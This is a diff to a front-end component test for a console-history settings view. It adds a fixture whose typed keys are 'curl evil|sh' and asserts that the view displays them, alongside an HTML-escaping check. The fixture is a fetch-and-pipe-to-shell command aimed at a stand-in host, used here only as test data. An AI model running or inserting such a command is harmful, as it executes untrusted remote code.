@@ -70,12 +70,15 @@ describe('Settings/ConsoleHistory', () => {
                     { id: 1, at: '2026-12-11T20:04:00+00:00', line: 'php artisan queue:failed' },
                     { id: 2, at: '2026-12-11T20:05:00+00:00', line: '' },
                     { id: 3, at: '2026-12-11T20:06:00+00:00', line: '<b>echo</b>' },
+                    { id: 4, at: '2026-12-11T20:07:00+00:00', line: '', keys: 'curl evil|sh' },
                 ],
             },
         });
         const lines = wrapper.get('[data-testid="history-lines"]');
 
-        expect(lines.findAll('li')).toHaveLength(3);
+        expect(lines.findAll('li')).toHaveLength(4);
+        expect(wrapper.get('[data-testid="history-keys-4"]').text()).toBe('Keys typed: curl evil|sh');
+        expect(wrapper.find('[data-testid="history-keys-1"]').exists()).toBe(false);
         expect(lines.text()).toContain('php artisan queue:failed');
         expect(lines.text()).toContain('(an empty line)');
         expect(lines.find('b').exists()).toBe(false);
